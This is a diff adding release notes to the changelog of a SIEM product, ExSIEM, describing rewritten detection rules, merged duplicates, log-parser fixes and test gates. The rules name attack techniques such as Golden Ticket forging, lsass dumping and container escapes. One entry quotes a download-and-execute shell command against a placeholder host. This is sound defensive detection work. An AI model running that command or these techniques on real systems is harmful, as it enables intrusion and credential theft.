@@ -3,6 +3,142 @@
 All notable changes to ExSIEM will be documented in this file.
 
 
+## [2.1066.0] - 2026-08-20
+
+### Thirteen more critical rules nothing had ever reached
+| Rule | Was | Now reads |
+|---|---|---|
+| Confluence/Jira Exploitation | `confluence.*RCE.*exploit` | the vulnerable endpoints themselves — `/json/setup-restore.action`, `setupadministrator.action`, `doenterpagevariables.action`, the `bootstrapStatusProvider` probe |
+| Connection to Known Malware C2 Infrastructure | `TI.*blocklist.*hit` | Palo Alto's command-and-control category, Fortinet's `Botnet.C&C`, Suricata's ET CNC / ETPRO TROJAN, Zscaler's Botnets category, a threat-feed or IOC **match** |
+| CVE-2024-1709 ConnectWise ScreenConnect | `CVE-2024-1709.*ScreenConnect` (wrong word order) | `/SetupWizard.aspx/` with a trailing segment, `PageService.ashx CreateUser` |
+| Container Runtime Escape Detected | `container.*breakout.*CVE` | the escape CVEs by id, a write to a cgroup `release_agent`, `/proc/self/exe` overwritten, runc leaking a descriptor, Leaky Vessels |
+| Container Escape via Host Mount | `hostPath.*mount.*/etc` | hostPath onto /etc, /proc, /sys, /root, the Docker socket mounted in, privileged together with hostPID |
+| Container Image Tampering in Transit | `container.*image.*tamper.*in.*transit` | cosign or notation failing to verify, a digest or checksum mismatch |
+| Container Image Critical Vulnerability | `image.*scan.*critical.*CVE` | the scanner **and** a real critical severity or a critical count of 1–9 |
+| Corporate Credentials Found on Dark Web | `dark.*web.*credential.*corp.*found` | SpyCloud, Recorded Future, Flashpoint, Constella, HIBP; combo lists, stealer logs, `breach_name` |
+| Corporate Data Posted on Ransomware Leak Site | `ransomware.*leak.*site.*corp.*data` | a leak or extortion site naming a victim, the current groups by name, a `.onion` portal publishing |
+| Covert Camera/Microphone Access | `camera.*access.*unauthorized.*process` | macOS TCC service names **plus** an implausible binary path, Windows CapabilityAccessManager, a process described as background/hidden/unsigned |
+| Credential Dumping Tool Detected | (survivor) | added `comsvcs.dll MiniDump` and procdump **against lsass** |
+| Configuration Data Destruction | `config.*file.*delete.*critical` | rm -rf / shred / truncate / Remove-Item against a config path, auditd DELETE under /etc, a GPO deleted |
+| Compromised Vendor Remote Access Tool | `SolarWinds.*style.*supply.*chain` | the RMM tools by name spawning a shell, or an agent installed outside the change window |
+
+### Eleven duplicates folded
+Three reverse-shell rules fired on one bash one-liner. Two Run-key rules differed by the word "Windows". `Credential Dumping Tool Signatures` was a **strict subset** of the survivor — every tool it named was already there, so it could only ever produce a second alert for the same event.
+
+`Container Sensitive Mount Detection`, `Credential Dumping Tool Signatures`, `Container Image with Critical CVE Deployed`, `ConnectWise ScreenConnect Exploit (CVE-2024-1708/1709)`, `Reverse Shell Detection`, `Linux Reverse Shell Execution`, `Registry Run Key Persistence`, `Container Breakout via CVE Exploit` — all retired into their survivors, which inherited everything each retired rule uniquely covered.
+
+Two boundaries corrected: raw cloud key shapes belong to `Cloud API Keys Exposed in Logs`, not the repository rule; and a generic `C2 … beacon` branch was tried in the known-infrastructure rule and **removed** — "it is a beacon" is what the Sliver, Cobalt Strike and Metasploit rules already say, so it spilled onto every framework scenario in the corpus.
+
+### One duplicate found by a decoy, not a rewrite
+The benign template written for a clean scan — `0 CRITICAL, 3 MEDIUM, 12 LOW` — raised `Container Image with Critical CVE Deployed` **100 times**. Its second condition was a bare `\bCRITICAL\b`. That is the same defect the rewrite had just fixed in its twin, sitting in a rule nobody was looking at. Writing the *benign* half of a detection is worth as much as writing the attack half.
+
+### A rule that shipped enabled and matched nothing
+Folding one extra branch into the Run-key rule took its regex to **617 characters**, past the 500-char ReDoS cap. It compiled. `tsc` passed. The seeder ran without complaint — and **dropped the condition**, because `resolveRuleLibrary` refuses a pattern the shape gate rejects. The rule shipped enabled, visible in the UI, matching nothing.
+
+Only the verification ledger caught it, and only after a full database seed and corpus run. The same fact is checkable from source in milliseconds, so invariant **850** now applies the seeder's own `isSafeRegexShape` to every rule condition at build time. Its first draft counted the `(?i)` prefix against the 500-char cap and failed three rules that are 497–499 characters and perfectly correct; the flag is stripped first, exactly as `resolveRuleLibrary` and `safeRegex` do.
+
+The cause was procedural, and worth stating plainly: every other pattern this session went through a prover that checks the cap, the shape gate, the hit cases and the benign cases. This one branch was appended directly to an existing pattern because it looked too small to need it.
+
+### Honest limits
+- **1,159 of 1,619 rules (72%) are still UNTESTED** — 349 critical, 610 high. This release moved 15.
+- 2,144 of 5,866 branches (37%) still need a verdict word. Reported every run, not gated.
+- Four releases have folded 28 duplicate rules. Every one was found by making a dead rule fire or by writing a benign decoy — there is still no way to count how many remain.
+
+### Gates
+- Detection efficacy **568/568**, floor ratcheted 544 → 568. 24 new scenarios, 17 new benign decoys.
+- False-positive rate **0.00%** across 394 benign templates.
+- Alert multiplicity mean **1.45**, worst 4, on 22 more detected events than the previous baseline.
+- Security-regression **3,091** invariants (new: 850). Reachability **100%**. Rule ledger DEAD **0**, NOISY **0**.
+- Dead-branch, substring-collision, parser claim-gate, healthy-state, repo-integrity: all clean.
+- PROVEN 451 → **458**, UNTESTED 1,174 → **1,159**.
+
+## [2.1065.0] - 2026-08-20
+
+### Fixed
+
+- **Zscaler — the web feed's client address was never read.** `cip` is the NSS web feed's own name for it; only the firewall feed's `csip` was in the list, so a blocked web transaction arrived with no source address and could not be tied to the workstation that made it.
+- **Zscaler — the reason a block happened was dropped.** `reason` says why the action was taken, and `dlpdict`/`dlpeng` name which dictionary matched under which engine. On a blocked upload those three are the entire security content, and the record said only that something at a URL had been stopped — no way to tell a malware block from a policy block from a customer-data exfiltration attempt.
+- **`"None"` is Zscaler's spelling of absent, not a name.** It was rendered verbatim, putting the word "None" exactly where a threat name goes on every clean transaction. A real threat name still reports.
+- **pgaudit's payload was never parsed.** The documented format is `AUDIT_TYPE,STATEMENT_ID,SUBSTATEMENT_ID,CLASS,COMMAND,OBJECT_TYPE,OBJECT_NAME,STATEMENT,PARAMETER`, and a `READ,SELECT,TABLE,public.cardholders` — the exact event pgaudit is deployed to produce — arrived as one prose string with no action, so the statement class, the command and the table touched were not queryable and no rule could group by object. Split by hand rather than by regex: the STATEMENT field is quoted and routinely contains commas, and a quote-aware regex over attacker-supplied SQL is the shape this repo keeps a ReDoS gate for.
+- **A MongoDB authentication failure carried no outcome.** mongod grades its severities by log verbosity rather than security — a failed authentication is `I`, the same letter as everything else the server says — so a password spray against the admin database produced a stream of records with no action, no outcome and no reason, the failure stated only inside `msg` as prose and indistinguishable at `info` from a successful login. Failed authentication is one of the few events where allow/deny genuinely IS the outcome, so naming it reads the record rather than inventing a verdict; the mechanism, the authentication database and the server's own error string now travel with it.
+
+### Gates
+
+- parser-universe block **3bz**, fifteen assertions through `parseLogLine`. Each fix fails on revert and none crashes. The block pins what the changes must not cost: a real threat name still survives the placeholder filter, an ordinary PostgreSQL line is still not read as pgaudit, and an ordinary mongod record keeps the server's own severity.
+- Both bounds on the hand-written CSV splitter are held: 200 quoted segments parse in linear time, and a pathological line is refused by the oversized-token guard before any parser reads it.
+- Ledger: **155 fixed, 2 open**.
+
+## [2.1064.0] - 2026-08-20
+
+### Eleven more critical rules nothing had ever reached
+Same cause as the twelve in 2.1061.0: every one needed the log to state a verdict.
+
+| Rule | Was | Now reads |
+|---|---|---|
+| Backup System Destruction | `backup.*system.*destroy` | a Veeam/Commvault/NetBackup/Rubrik/Cohesity job or repository deleted, `Remove-VBRBackup`, an expiry forced to zero, immutability switched off |
+| Badge Cloning Suspected | `card.*clone.*physical.*access` | a credential called out as cloned, the same card at two readers, impossible travel between sites, a Wiegand facility-code mismatch |
+| BlueKeep CVE-2019-0708 | `BlueKeep.*exploit` | `MS_T120` bound to a non-default channel index — what the exploit does and nothing legitimate does |
+| Bootkit Installation Detected | `bootkit.*detect` | BlackLotus, CosmicStrand, ESPecter, MoonBounce, LoJax, TrickBoot, Bootkitty; a raw write to PhysicalDrive0; `bootmgfw.efi` replaced; Secure Boot or integrity checking turned off |
+| Break-Glass Emergency Account | `break.*glass.*account.*login` | the account naming conventions next to a sign-in, an activation, or a vault checkout |
+| Business Email Compromise Detected | `BEC.*impostor` ×6 | Proofpoint's impostor classification and score, a display-name spoof of an exec, a reply-to that differs from the sender, a payment-detail change carrying urgency |
+| Golden Ticket Attack Detected | `Golden.*Ticket.*lifetime.*10.*years` | mimikatz `kerberos::golden`, Rubeus, `ticketer.py`, a krbtgt double password reset, a ticket lifetime quoted in years |
+| Carbon Black Critical Alert | any `CB_ANALYTICS` line | a severity that is actually 7–10 or critical/high, or a malware/ransomware reason code |
+| Carbon Black/CrowdStrike Sensor Disabled | `CrowdStrike.*sensor.*disabled` | `CSFalconService`/`csagent`/`cbdefense` next to a stop verb, Falcon's reduced-functionality mode, tamper or real-time protection turned off |
+| CI/CD Pipeline Secret Exposure | `password=`, `token=`, `secret=` | a known credential variable assigned an unmasked value, or the runner reporting that masking failed |
+| Windows Boot Configuration Modified | (survivor, unchanged) | — |
+
+### Eight more duplicates the rewrites exposed
+Same mechanism as last release, and it keeps holding: a rule that cannot fire never co-fires, so the multiplicity bench is blind to it until something makes it fire.
+
+- **Boot or Pre-OS Malware (Bootkit)** and **Boot/Pre-OS Bootloader Persistence** → `Bootkit Installation Detected`. Three rules, one event, one vocabulary.
+- **Cached Kerberos Ticket Golden Ticket Indicators** → `Golden Ticket Attack Detected` — the rule rewritten earlier *in this same release*.
+- **Windows Boot Configuration Data (BCD) Modification** → `Windows Boot Configuration Modified`. The survivor is the HIGH one: `bcdedit /set` is also how an administrator troubleshoots a boot problem.
+- **AD AdminSDHolder Modification** → `AdminSDHolder Modification`. The clearest name collision in the library — two criticals on the same AD object, differing by the letters "AD ", mapped to two different ATT&CK techniques.
+- **Badge Cloning/Physical Access Anomaly** → `Badge Cloning Suspected`; **BlackCat/ALPHV Ransomware Precursor** → `ALPHV/BlackCat Ransomware Indicators`; **BEC - Wire Transfer Request** → `Business Email Compromise Detected`.
+
+Three boundaries corrected so one event raises one alert: shadow copies and `wbadmin` belong to `Shadow Copy Deletion`, not the backup-product rule; `bcdedit` belongs to the BCD rule, not `Shadow Copy Deletion`; badge cloning belongs to the rule named for it.
+
+### Two defects the benches caught mid-batch
+**A severity-3 alert raised a CRITICAL.** `Carbon Black Critical Alert` matched any line carrying `CB_ANALYTICS`. The rule's name was the only thing filtering by severity, and names do not filter. Invariant **847** now checks that a severity-9 alert fires it and a severity-3 alert does not.
+
+**The EDR installer tripped the EDR tamper rule.** The rewritten sensor rule read the bare service name `CSFalconService` — which the CrowdStrike installer cycles on every version upgrade. 100 alerts, on a benign template the corpus holds *specifically* to catch this. A stop, delete, unload or uninstall verb now has to be next to the name.
+
+### A rule that could not fire, for a reason worth writing down
+`CI/CD Pipeline Secret Exposure` gated on the parsed `source` field spelling out "GitHub Actions" or "Jenkins", while its message half matched `password=` and `token=` — substrings in the ordinary output of almost any build. The source gate was the only thing holding it back, and it also meant a runner logging through plain syslog was invisible. The message condition now reads a genuinely exposed secret and the gate is gone.
+
+The first draft of the invariant for this said a product name in a `source` gate is always a defect. It is not: **13 parsers emit exactly those strings** — "Jenkins", "GitHub Actions", "GitLab CI Runner", "CircleCI" — so for the records they claim the gate is precise and correct. Two correct rules would have been failed. Number **848** is kept in the file as a retired check with the reasoning intact, rather than reused.
+
+### A gate that catches "reachable in fact, unprovable by the instrument"
+The Carbon Black rewrite used `[^a-z\n]` as a separator class. The reachability generator fills a gap with letters, so it could not construct a satisfying string and the rule graded UNKNOWN — reachable in reality, unprovable by the audit, which for a gate is the same thing. Invariant **849** fails any rule regex using a letter-excluding negated class; spelling the separator out costs nothing. Its first draft failed five rules using `[^)]` and `[^&\s\n]`, which are correct — those still admit letters — so it was narrowed before shipping, and it then caught a rule shipped in the *previous* release.
+
+### Honest limits
+- **1,174 of 1,627 rules (72%) are still UNTESTED** — 364 critical, 610 high. This release moved 17 of them.
+- 2,160 of 5,873 branches (37%) still need a verdict word. Reported every run, not gated.
+- The duplicate clusters keep appearing because the only way to find them is to make a dead rule fire. There is no way to know how many remain without doing that work rule by rule.
+
+### Gates
+- Detection efficacy **544/544**, floor ratcheted 522 → 544. 22 new scenarios, 17 new benign decoys.
+- False-positive rate **0.00%** across 377 benign templates.
+- Alert multiplicity mean **1.45**, worst 4, on 22 more detected events than the previous baseline.
+- Security-regression **3,090** invariants; reachability back to **100%**.
+- Dead-branch, substring-collision, parser claim-gate, healthy-state, repo-integrity: all clean.
+- Rule ledger: PROVEN 443 → **451**, UNTESTED 1,191 → **1,174**, DEAD 0, NOISY 0.
+
+## [2.1063.0] - 2026-08-20
+
+### Fixed
+
+- **`ENS ` matched the tail of "tokens".** The McAfee/Trellix entry guard listed `ENS ` under `/i` with no left boundary, so any word ending in "ens" before a space — tokens, screens, opens, happens, listens — claimed the record. An HAProxy access log ending `"POST /v1/tokens HTTP/2.0"` was rendered as `McAfee event `: empty message, source `mcafee-ens`, category `web_filtering`, status dropped. The same expression sits one line further on in the product classifier, where it could file a genuine ePO record under the wrong McAfee product because of an unrelated word in its message. ENS is an initialism and is now matched case-sensitively on both boundaries.
+- **A Netskope alert reported as Skyhigh.** The Skyhigh CASB gate resolved `service` from `obj.app` — every CASB's spelling, not Skyhigh's — and accepted a `user` in place of a policy name, which amounts to "any JSON with a type, an app and a user". A Netskope DLP alert matched it and was attributed to a different vendor, with `srcip` dropped. Netskope's own parser had declined it first: an alert record carries neither `risk_level_id` nor `appcategory`, but does carry `alert_type`, `ccl`, `dlp_incident_id` and `access_method` — Netskope's own vocabulary, not markers invented to make a probe match.
+- **`policy="?"` is not a policy.** Skyhigh rendered a literal `?` for any field the record lacked, so an absent policy arrived as a string an analyst can search for and a rule can match. It also read no source address at all, on a CASB record whose purpose is to say where the access came from.
+- **A shell command filed as a user agent.** The Apache-combined fallback accepted any trailing quoted string that merely *contained* `curl`, `wget` or `python`. A Docker exec line ending `cmd="/bin/sh -c curl http://203.0.113.66/a.sh | sh"` therefore turned a download-and-execute into `fields.userAgent`. Real agents are `Product/version` and begin with the product token; `curl/7.68.0` still reads as one.
+- **Salesforce stated an outcome the record did not.** `status=ok` was written onto every ReportExport, so a failed export and one that reports no status read identically. And `LoginAs` dropped `DELEGATED_USER_NAME`, the entire content of an impersonation event — an administrator opening a session as another account sat at `info`, indistinguishable from that account's own login. The operator stays in the user column; the impersonated account is now the message and `fields.targetUser`.
+
+### Gates
+
+- parser-universe block **3by**, sixteen assertions through `parseLogLine`. Each of the four fixes fails on revert and none crashes. The block also pins what the tightenings must not cost: a real ENS threat event is still claimed, Skyhigh's own documented shape still parses (with its address), `curl/7.68.0` is still a user agent, and an ordinary Salesforce login is still `info`.
+- Ledger: **151 fixed, 2 open**.
+
 ## [2.1062.0] - 2026-08-20
 
 Build 52's external audit closed with five confirmed P2 findings and no P1s. All five are fixed here. Each one is reproduced first, and the reproduction is what the test now holds.
